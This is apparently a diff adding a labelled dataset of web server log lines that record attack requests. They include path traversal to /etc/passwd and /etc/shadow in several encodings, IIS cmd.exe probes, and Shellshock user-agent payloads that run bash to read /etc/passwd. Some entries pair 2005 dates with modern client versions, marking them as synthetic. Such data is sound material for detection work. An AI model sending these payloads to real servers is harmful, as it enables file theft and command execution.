@@ -1,0 +1,42 @@
+c139194c-6c36-4524-afa5-8e91f08f0155 | 203.0.113.88 - - [Mon Oct 10 13:56:20 2005] "GET /index.php?page=../../../../../../../../etc/passwd HTTP/1.1" 200 2480 "-" "python-requests/2.28.1"
+d992b14f-3c83-42f2-a96d-6958bcc8e001 | [Sat Jun 18 05:00:24 2005] [error] [client 81.66.182.131] File does not exist: /var/www/html/scripts/..\xc0\xaf..
+39d47580-f364-4704-8d19-1f1c5c26daf5 | [Tue Jul 12 22:50:49 2005] [error] [client 221.221.159.103] File does not exist: /var/www/html/scripts/..\xc1\x9c..
+f2b9b722-e9f1-4ee3-b3bd-cfa571f11df9 | [Fri Jun 10 21:02:56 2005] [error] [client 61.142.136.20] File does not exist: /var/www/html/MSADC
+73e99183-dd9e-46af-9062-77e8325fb0f6 | 203.0.113.15 - - [Fri Nov 04 15:48:16 2005] "GET /cmd.exe?c+dir HTTP/1.1" 404 202 "-" "curl/7.81.0"
+91b4d0cc-b7f5-4085-81c9-80dd0d024537 | [Tue Jun 28 05:39:37 2005] [error] [client 71.16.50.10] File does not exist: /var/www/html/scripts/..\xc0\xaf..
+271571ce-371e-44f4-8778-d185a0940b09 | 203.0.113.45 - - [Fri Nov 04 15:31:02 2005] "GET /image.php?file=../../../../../../etc/passwd HTTP/1.1" 200 1205 "-" "python-requests/2.28.1"
+c63cecb6-3d3b-479f-bf86-aee2ce34c673 | [Mon Jun 20 09:32:12 2005] [error] [client 61.185.32.30] File does not exist: /var/www/html/scripts/..\xc1\x9c..
+0d03700b-1b4f-494c-b482-31bdda93f7d3 | 203.0.113.45 - - [Fri Nov 04 15:31:25 2005] "GET /cgi-bin/test.cgi HTTP/1.1" 200 342 "-" "() { :;}; /bin/bash -c 'echo vulnerable'"
+3ff95806-8151-4d59-abec-3c43fab476fe | [Thu Jun 16 22:49:22 2005] [error] [client 218.169.115.156] File does not exist: /var/www/html/msadc
+30345fb9-8d48-4560-8285-679f8f2610af | 203.0.113.15 - - [Fri Nov 04 15:48:10 2005] "GET /../../../../etc/passwd HTTP/1.1" 400 245 "-" "curl/7.81.0"
+2e2d14f2-0e85-411d-8013-5ce4ffeace2c | [Fri Jun 10 20:23:18 2005] [error] [client 210.22.201.118] File does not exist: /var/www/html/scripts/root.exe
+62725ea1-ab7c-4463-b10d-b1941ac5ed97 | [Sun Jun 12 13:55:56 2005] [error] [client 24.163.159.161] File does not exist: /var/www/html/scripts/..%5c..
+d713f500-5e23-4f45-b389-e8f9e3fdad60 | 203.0.113.45 - - [Fri Nov 04 15:31:35 2005] "GET /cgi-bin/test.cgi HTTP/1.1" 200 54 "-" "() { :;}; /bin/bash -c 'cat /etc/passwd'"
+55b3b52c-8a40-4639-bd74-0e9c1193cd1d | 203.0.113.88 - - [Mon Oct 10 13:56:19 2005] "GET /cgi-bin/cmd.exe?c+dir HTTP/1.1" 404 209 "-" "python-requests/2.28.1"
+8db823ba-f1d4-4412-b8bb-7a53e912e4a9 | 203.0.113.45 - - [Fri Nov 04 15:31:05 2005] "GET /image.php?file=../../../../../../etc/shadow HTTP/1.1" 403 218 "-" "python-requests/2.28.1"
+67994b05-739f-4267-ae3d-191778491e0c | [Sat Jul 16 23:01:01 2005] [error] [client 203.112.195.156] File does not exist: /var/www/html/scripts/..%2f..
+4048e542-9bed-407e-93d4-8bf52744fda5 | [Tue Jun 21 15:31:20 2005] [error] [client 69.218.26.212] File does not exist: /var/www/html/scripts/..%2f..
+a2fa8915-f396-4f7b-8122-695a41452730 | [Sun Jul 03 22:03:48 2005] [error] [client 218.26.162.216] File does not exist: /var/www/html/scripts/..%2f..
+6308f64b-1640-47ac-94bc-710bcc2c9185 | 203.0.113.88 - - [Mon Oct 10 13:56:21 2005] "GET /%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd HTTP/1.1" 400 312 "-" "python-requests/2.28.1"
+ed0a0d34-e6a0-47ba-8257-f11da81aac11 | 203.0.113.45 - - [Fri Nov 04 15:31:03 2005] "GET /image.php?file=..%5c..%5c..%5c..%5cetc%5cpasswd HTTP/1.1" 200 1205 "-" "python-requests/2.28.1"
+5c280cfe-82be-4e54-b377-d5b8bb9bf643 | 203.0.113.88 - - [Mon Oct 10 13:56:19 2005] "GET /scripts/..%c0%af../winnt/system32/cmd.exe?c+dir HTTP/1.1" 404 209 "-" "python-requests/2.28.1"
+e81b38e4-d28b-4369-b0e6-4a48f80b2348 | [Thu Jun 16 05:37:25 2005] [error] [client 220.176.190.155] File does not exist: /var/www/html/_mem_bin
+908fc58b-8baa-4f2b-8032-b9f9c466da0c | [Mon Jun 27 21:18:30 2005] [error] [client 218.58.63.241] File does not exist: /var/www/html/scripts/..%5c..
+ea4bd4b7-a1c6-43df-8a10-829b0626f73c | [Sat Jun 11 21:20:09 2005] [error] [client 218.87.132.28] File does not exist: /var/www/html/c
+d9077fc2-92c2-40fc-9032-a71adfde5111 | 203.0.113.45 - - [Fri Nov 04 15:31:22 2005] "GET /scripts/..%c0%af../winnt/system32/cmd.exe?c+dir HTTP/1.1" 404 209 "-" "python-requests/2.28.1"
+c7d54088-083e-45b5-a5da-086dfbcf281c | 203.0.113.15 - - [Fri Nov 04 15:48:11 2005] "GET /%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd HTTP/1.1" 404 210 "-" "curl/7.81.0"
+d7fff3e6-759b-4afb-9c03-9adf6c8cf3c8 | [Sun Jun 12 22:21:21 2005] [error] [client 68.251.32.120] File does not exist: /var/www/html/_vti_bin
+efae06f8-3f47-4e21-a76b-2518aa3cce0c | 203.0.113.88 - - [Mon Oct 10 13:56:18 2005] "GET /../../../../../../../../etc/passwd HTTP/1.1" 400 312 "-" "python-requests/2.28.1"
+51679f0b-4af3-46e2-b59d-c39d63425846 | [Fri Jun 17 04:54:59 2005] [error] [client 194.106.165.14] File does not exist: /var/www/html/scripts/..\xc1\x1c..
+b1b864df-226f-483c-9712-1d6c8c7e4020 | 203.0.113.15 - - [Fri Nov 04 15:48:14 2005] "GET /cgi-bin/../../../../etc/passwd HTTP/1.1" 404 221 "-" "curl/7.81.0"
+ae39ec50-fe39-43bd-a464-3131c40666a3 | [Tue Jun 21 20:53:29 2005] [error] [client 218.27.150.162] File does not exist: /var/www/html/scripts/root.exe
+06dd8d0d-83ba-4983-8fb1-2a30e28429a3 | [Mon Jul 04 08:40:49 2005] [error] [client 212.217.69.154] File does not exist: /var/www/html/scripts/..\xc1\x1c..
+0dbae9fa-c5e2-46f1-8902-605ba7b94d95 | 203.0.113.88 - - [Mon Oct 10 13:56:18 2005] "GET /images/..%5c..%5c/etc/passwd HTTP/1.1" 404 209 "-" "python-requests/2.28.1"
+9660420d-54dd-464d-9611-99309b418c91 | 203.0.113.15 - - [Fri Nov 04 15:48:12 2005] "GET /..%5c..%5c/etc/passwd HTTP/1.1" 404 208 "-" "curl/7.81.0"
+2cadbcf3-10d8-4a5a-a4b8-f0bd366c2e8b | 203.0.113.15 - - [Fri Nov 04 15:48:28 2005] "GET /assets/..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd%00 HTTP/1.1" 400 215 "-" "curl/7.81.0"
+add3e969-10a1-453d-afec-cceec170062f | [Sun Jun 12 01:23:48 2005] [error] [client 203.112.195.156] File does not exist: /var/www/html/d
+0aefcf60-9a83-4bc3-9c7a-25933a3450c1 | 203.0.113.88 - - [Mon Oct 10 13:56:17 2005] "GET /..%5c..%5c/etc/passwd HTTP/1.1" 400 312 "-" "python-requests/2.28.1"
+421fca18-fbf9-41eb-92ce-6d5031a4ea1d | [Mon Jun 20 20:15:23 2005] [error] [client 221.215.149.42] File does not exist: /var/www/html/scripts/..%5c..
+ae80cee7-0e93-4dd7-8664-9c4421c25eb4 | 203.0.113.15 - - [Fri Nov 04 15:48:18 2005] "GET /scripts/..%255c../winnt/system32/cmd.exe?/c+dir HTTP/1.1" 404 218 "-" "curl/7.81.0"
+8620553e-6069-44a2-b6c6-016e3bb3c8cf | 203.0.113.45 - - [Fri Nov 04 15:31:23 2005] "GET /cgi-bin/status?cmd=id HTTP/1.1" 404 209 "-" "python-requests/2.28.1"
+cb2520be-eae0-443f-a7a6-1f7b7b268ab6 | [Sat Jul 16 22:59:42 2005] [error] [client 203.112.195.156] File does not exist: /var/www/html/scripts/root.exe
